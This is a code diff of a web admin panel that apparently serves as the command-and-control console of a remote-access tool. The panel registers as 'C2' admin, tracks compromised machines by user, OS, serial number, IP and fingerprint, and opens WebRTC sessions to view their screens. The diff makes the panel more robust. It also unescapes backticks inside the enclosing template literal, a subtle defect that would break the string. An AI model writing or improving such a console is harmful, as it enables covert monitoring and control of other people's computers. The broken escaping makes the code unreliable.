@@ -1530,7 +1530,7 @@ const adminHTML = `
  </div>
 
  <!-- Interactive JavaScript -->
- <script>
+<script>
  const protocol = window.location.protocol === 'https:' ? 'wss:' : 'ws:';
  const host = window.location.host;
  const wsUrl = protocol + '//' + host + '/';
@@ -1541,249 +1541,296 @@ const adminHTML = `
  const remoteVideo = document.getElementById('remoteVideo');
 
  ws.onopen = () => {
- console.log("Admin connected to C2");
- ws.send(JSON.stringify({ type: 'register_admin' }));
+     console.log("Admin connected to C2");
+     ws.send(JSON.stringify({ type: 'register_admin' }));
  };
 
  ws.onmessage = (event) => {
- try {
- const data = JSON.parse(event.data);
+     try {
+         const data = JSON.parse(event.data);
 
- if (data.type === 'registered') {
- ws.isAdmin = true;
- }
- else if (data.type === 'init_users') {
- users = {};
- data.users.forEach(user => {
- users[user.id] = {
- status: user.status === 'Online' ? 'Online' : 'Offline',
- info: { os: user.os, user: user.user },
- lastSeen: user.last_seen * 1000,
- sessionActive: false,
- serialNumber: user.serial_number,
- ip: user.ip,
- fingerprint: user.fingerprint
- };
- });
- renderUsers();
- }
- else if (data.type === 'user_update') {
- if (!users[data.id]) {
- users[data.id] = {
- status: 'Online',
- info: data.info,
- lastSeen: data.lastSeen,
- sessionActive: false,
- serialNumber: data.info.serialNumber || 'N/A',
- ip: data.info.ip || 'Unknown',
- fingerprint: data.info.fingerprint || 'N/A'
- };
- } else {
- users[data.id].status = 'Online';
- users[data.id].info = data.info;
- users[data.id].lastSeen = data.lastSeen;
- users[data.id].sessionActive = false;
- }
- renderUsers();
- }
- else if (data.type === 'heartbeat') {
- if (users[data.id]) {
- users[data.id].lastSeen = Date.now();
- users[data.id].status = 'Online';
- renderUsers();
- }
- }
- else if (data.type === 'offer') {
- handleWebRTCOffer(data.sdp, data.targetId);
- }
- else if (data.type === 'candidate') {
- handleWebRTCCandidate(data.candidate, data.targetId);
- }
- else if (data.type === 'session_active') {
- if (users[data.agentId]) {
- users[data.agentId].sessionActive = true;
- users[data.agentId].status = 'Online';
- renderUsers();
- }
- }
- else if (data.type === 'refresh_users') {
- // Refresh logic handled by real-time updates
- }
- } catch (e) {
- console.error("Error parsing message:", e);
- }
+         if (data.type === 'registered') {
+             ws.isAdmin = true;
+         }
+         else if (data.type === 'init_users') {
+             users = {};
+             data.users.forEach(user => {
+                 users[user.id] = {
+                     status: user.status === 'Online' ? 'Online' : 'Offline',
+                     info: { os: user.os, user: user.user },
+                     lastSeen: user.last_seen * 1000,
+                     sessionActive: false,
+                     serialNumber: user.serial_number,
+                     ip: user.ip,
+                     fingerprint: user.fingerprint
+                 };
+             });
+             renderUsers();
+         }
+         else if (data.type === 'user_update') {
+             if (!users[data.id]) {
+                 users[data.id] = {
+                     status: 'Online',
+                     info: data.info,
+                     lastSeen: data.lastSeen,
+                     sessionActive: false,
+                     serialNumber: data.info.serialNumber || 'N/A',
+                     ip: data.info.ip || 'Unknown',
+                     fingerprint: data.info.fingerprint || 'N/A'
+                 };
+             } else {
+                 users[data.id].status = 'Online';
+                 users[data.id].info = data.info;
+                 users[data.id].lastSeen = data.lastSeen;
+                 users[data.id].sessionActive = false;
+             }
+             renderUsers();
+         }
+         else if (data.type === 'heartbeat') {
+             if (users[data.id]) {
+                 users[data.id].lastSeen = Date.now();
+                 users[data.id].status = 'Online';
+                 renderUsers();
+             }
+         }
+         else if (data.type === 'offer') {
+             handleWebRTCOffer(data.sdp, data.targetId);
+         }
+         else if (data.type === 'candidate') {
+             handleWebRTCCandidate(data.candidate, data.targetId);
+         }
+         else if (data.type === 'session_active') {
+             if (users[data.agentId]) {
+                 users[data.agentId].sessionActive = true;
+                 users[data.agentId].status = 'Online';
+                 renderUsers();
+             }
+         }
+         else if (data.type === 'refresh_users') {
+             // Refresh logic handled by real-time updates
+         }
+     } catch (e) {
+         console.error("Error parsing message:", e);
+     }
  };
 
  function getSession(targetId) {
- if (!sessions[targetId]) {
- sessions[targetId] = {
- pc: new RTCPeerConnection({
- iceServers: [{ urls: 'stun:stun.l.google.com:19302' }]
- }),
- candidates: []
- };
+     // If a session already exists for this ID, we might want to reuse it, 
+     // but for stability, we often recreate it on new offers to avoid state errors.
+     // Here we just return the existing one if it exists, otherwise create new.
+     if (!sessions[targetId]) {
+         sessions[targetId] = {
+             pc: new RTCPeerConnection({
+                 iceServers: [{ urls: 'stun:stun.l.google.com:19302' }]
+             }),
+             candidates: []
+         };
 
- const pc = sessions[targetId].pc;
+         const pc = sessions[targetId].pc;
 
- pc.ontrack = (event) => {
- remoteVideo.srcObject = event.streams[0];
- document.getElementById('connectingState').style.display = 'none';
- };
+         pc.ontrack = (event) => {
+             remoteVideo.srcObject = event.streams[0];
+             document.getElementById('connectingState').style.display = 'none';
+         };
 
- pc.onicecandidate = (event) => {
- if (event.candidate) {
- ws.send(JSON.stringify({
- type: 'candidate',
- targetId: targetId,
- candidate: event.candidate
- }));
- }
- };
+         pc.onicecandidate = (event) => {
+             if (event.candidate) {
+                 ws.send(JSON.stringify({
+                     type: 'candidate',
+                     targetId: targetId,
+                     candidate: event.candidate
+                 }));
+             }
+         };
 
- pc.oniceconnectionstatechange = () => {
- const state = pc.iceConnectionState;
- if (state === 'disconnected' || state === 'failed') {
- closeSession(null, true);
- }
- };
- }
- return sessions[targetId];
+         pc.oniceconnectionstatechange = () => {
+             const state = pc.iceConnectionState;
+             if (state === 'disconnected' || state === 'failed') {
+                 closeSession(null, true);
+             }
+         };
+     }
+     return sessions[targetId];
  }
 
  async function handleWebRTCOffer(offerSDP, targetId) {
- const session = getSession(targetId);
- const pc = session.pc;
+     const session = getSession(targetId);
+     const pc = session.pc;
 
- try {
- await pc.setRemoteDescription(new RTCSessionDescription(offerSDP));
+     try {
+         // Clear any pending candidates from previous attempts
+         session.candidates = [];
 
- while (session.candidates.length > 0) {
- const candidate = session.candidates.shift();
- await pc.addIceCandidate(new RTCIceCandidate(candidate));
- }
+         await pc.setRemoteDescription(new RTCSessionDescription(offerSDP));
 
- const answer = await pc.createAnswer();
- await pc.setLocalDescription(answer);
+         // Add any queued candidates
+         while (session.candidates.length > 0) {
+             const candidate = session.candidates.shift();
+             await pc.addIceCandidate(new RTCIceCandidate(candidate));
+         }
 
- ws.send(JSON.stringify({
- type: 'answer',
- targetId: targetId,
- sdp: pc.localDescription
- }));
- } catch (err) {
- console.error("[WEBRTC] Error handling offer:", err);
- }
+         const answer = await pc.createAnswer();
+         await pc.setLocalDescription(answer);
+
+         ws.send(JSON.stringify({
+             type: 'answer',
+             targetId: targetId,
+             sdp: pc.localDescription
+         }));
+     } catch (err) {
+         console.error("[WEBRTC] Error handling offer:", err);
+     }
  }
 
  function handleWebRTCCandidate(candidate, targetId) {
- const session = getSession(targetId);
-
- if (session.pc.remoteDescription) {
- session.pc.addIceCandidate(new RTCIceCandidate(candidate))
- .catch(err => console.error("[WEBRTC] Error adding candidate:", err));
- } else {
- session.candidates.push(candidate);
- }
+     const session = sessions[targetId];
+     
+     if (session && session.pc.remoteDescription) {
+         session.pc.addIceCandidate(new RTCIceCandidate(candidate))
+             .catch(err => console.error("[WEBRTC] Error adding candidate:", err));
+     } else {
+         // Queue candidate if remote description isn't set yet
+         if (session) {
+             session.candidates.push(candidate);
+         }
+     }
  }
 
  function closeSession(e, force = false) {
- if(e) e.preventDefault();
- document.getElementById('sessionModal').classList.remove('active');
- 
- Object.keys(sessions).forEach(sid => {
- if(sessions[sid].pc) sessions[sid].pc.close();
- delete sessions[sid];
- });
- remoteVideo.srcObject = null;
- document.getElementById('connectingState').style.display = 'block';
+     if(e) e.preventDefault();
+     document.getElementById('sessionModal').classList.remove('active');
+     
+     Object.keys(sessions).forEach(sid => {
+         if(sessions[sid].pc) {
+             sessions[sid].pc.close();
+         }
+         delete sessions[sid];
+     });
+     
+     if (remoteVideo) {
+         remoteVideo.srcObject = null;
+     }
+     
+     const connectingState = document.getElementById('connectingState');
+     if (connectingState) {
+         connectingState.style.display = 'block';
+     }
  }
 
  function renderUsers() {
- const grid = document.getElementById('table-body');
- grid.innerHTML = '';
- 
- let total = Object.keys(users).length;
- let online = 0;
- let offline = 0;
- let activeSessions = 0;
+     const grid = document.getElementById('table-body');
+     if (!grid) return;
+     
+     grid.innerHTML = '';
+     
+     let total = Object.keys(users).length;
+     let online = 0;
+     let offline = 0;
+     let activeSessions = 0;
 
- for (const [id, data] of Object.entries(users)) {
- if (data.status === 'Online') {
- online++;
- if (data.sessionActive) activeSessions++;
- } else {
- offline++;
- }
- 
- const row = document.createElement('div');
- row.className = 'table-row';
- row.onclick = () => openSession(id);
- 
- const lastSeenStr = data.lastSeen ? new Date(data.lastSeen).toLocaleTimeString() : 'Never';
- 
- row.innerHTML = \`
- <div class="custom-checkbox"></div>
- <div class="machine-info">
- <div class="name"><i class="fa-solid fa-desktop"></i> \${id}</div>
- <div class="company">\${data.info.user || 'Unknown User'} | \${data.info.os || 'Unknown OS'}</div>
- </div>
- <div>\${data.serialNumber || 'N/A'}</div>
- <div>\${data.info.os || 'N/A'} / \${data.info.user || 'N/A'}</div>
- <div>\${lastSeenStr}</div>
- <div class="status">
- <div class="status-dot \${data.status === 'Online' ? 'online' : 'offline'}"></div>
- <span>\${data.status}</span>
- </div>
- \`;
- 
- grid.appendChild(row);
- }
+     for (const [id, data] of Object.entries(users)) {
+         if (data.status === 'Online') {
+             online++;
+             if (data.sessionActive) activeSessions++;
+         } else {
+             offline++;
+         }
+         
+         const row = document.createElement('div');
+         row.className = 'table-row';
+         row.onclick = () => openSession(id);
+         
+         const lastSeenStr = data.lastSeen ? new Date(data.lastSeen).toLocaleTimeString() : 'Never';
+         
+         row.innerHTML = `
+             <div class="custom-checkbox"></div>
+             <div class="machine-info">
+                 <div class="name"><i class="fa-solid fa-desktop"></i> ${id}</div>
+                 <div class="company">${data.info.user || 'Unknown User'} | ${data.info.os || 'Unknown OS'}</div>
+             </div>
+             <div>${data.serialNumber || 'N/A'}</div>
+             <div>${data.info.os || 'N/A'} / ${data.info.user || 'N/A'}</div>
+             <div>${lastSeenStr}</div>
+             <div class="status">
+                 <div class="status-dot ${data.status === 'Online' ? 'online' : 'offline'}"></div>
+                 <span>${data.status}</span>
+             </div>
+         `;
+         
+         grid.appendChild(row);
+     }
 
- document.getElementById('totalUsers').textContent = total;
- document.getElementById('onlineUsers').textContent = online;
- document.getElementById('offlineUsers').textContent = offline;
- document.getElementById('activeSessions').textContent = activeSessions;
+     const totalEl = document.getElementById('totalUsers');
+     const onlineEl = document.getElementById('onlineUsers');
+     const offlineEl = document.getElementById('offlineUsers');
+     const activeEl = document.getElementById('activeSessions');
+     
+     if (totalEl) totalEl.textContent = total;
+     if (onlineEl) onlineEl.textContent = online;
+     if (offlineEl) offlineEl.textContent = offline;
+     if (activeEl) activeEl.textContent = activeSessions;
  }
 
  function filterTable() {
- const input = document.getElementById('searchInput').value.toLowerCase();
- const rows = document.querySelectorAll('.table-row');
- 
- rows.forEach(row => {
- const name = row.querySelector('.machine-info .name').textContent.toLowerCase();
- const user = row.querySelector('.machine-info .company').textContent.toLowerCase();
- 
- if (name.includes(input) || user.includes(input)) {
- row.style.display = '';
- } else {
- row.style.display = 'none';
- }
- });
+     const input = document.getElementById('searchInput');
+     if (!input) return;
+     
+     const value = input.value.toLowerCase();
+     const rows = document.querySelectorAll('.table-row');
+     
+     rows.forEach(row => {
+         const name = row.querySelector('.machine-info .name')?.textContent.toLowerCase() || '';
+         const user = row.querySelector('.machine-info .company')?.textContent.toLowerCase() || '';
+         
+         if (name.includes(value) || user.includes(value)) {
+             row.style.display = '';
+         } else {
+             row.style.display = 'none';
+         }
+     });
  }
 
  function openSession(targetId) {
- document.getElementById('sessionModal').classList.add('active');
- document.getElementById('modalMachineName').textContent = "Connecting to " + targetId;
- 
- const session = getSession(targetId);
- const pc = session.pc;
+     const modal = document.getElementById('sessionModal');
+     if (modal) {
+         modal.classList.add('active');
+     }
+     
+     const machineNameEl = document.getElementById('modalMachineName');
+     if (machineNameEl) {
+         machineNameEl.textContent = "Connecting to " + targetId;
+     }
+     
+     const connectingState = document.getElementById('connectingState');
+     if (connectingState) {
+         connectingState.style.display = 'block';
+     }
 
- pc.createOffer()
- .then(offer => pc.setLocalDescription(offer))
- .then(() => {
- ws.send(JSON.stringify({
- type: 'offer',
- targetId: targetId,
- sdp: pc.localDescription
- }));
- })
- .catch(err => console.error("[WEBRTC] Error creating offer:", err));
+     // Reset session for this ID to ensure clean state
+     if (sessions[targetId]) {
+         sessions[targetId].pc.close();
+         delete sessions[targetId];
+     }
+
+     const session = getSession(targetId);
+     const pc = session.pc;
+
+     pc.createOffer()
+         .then(offer => pc.setLocalDescription(offer))
+         .then(() => {
+             ws.send(JSON.stringify({
+                 type: 'offer',
+                 targetId: targetId,
+                 sdp: pc.localDescription
+             }));
+         })
+         .catch(err => console.error("[WEBRTC] Error creating offer:", err));
  }
 
  function openNewSession() {
- alert("Select a machine from the list to start a session.");
+     alert("Select a machine from the list to start a session.");
  }
- </script>
+</script>
 </body>
 </html>
 `;
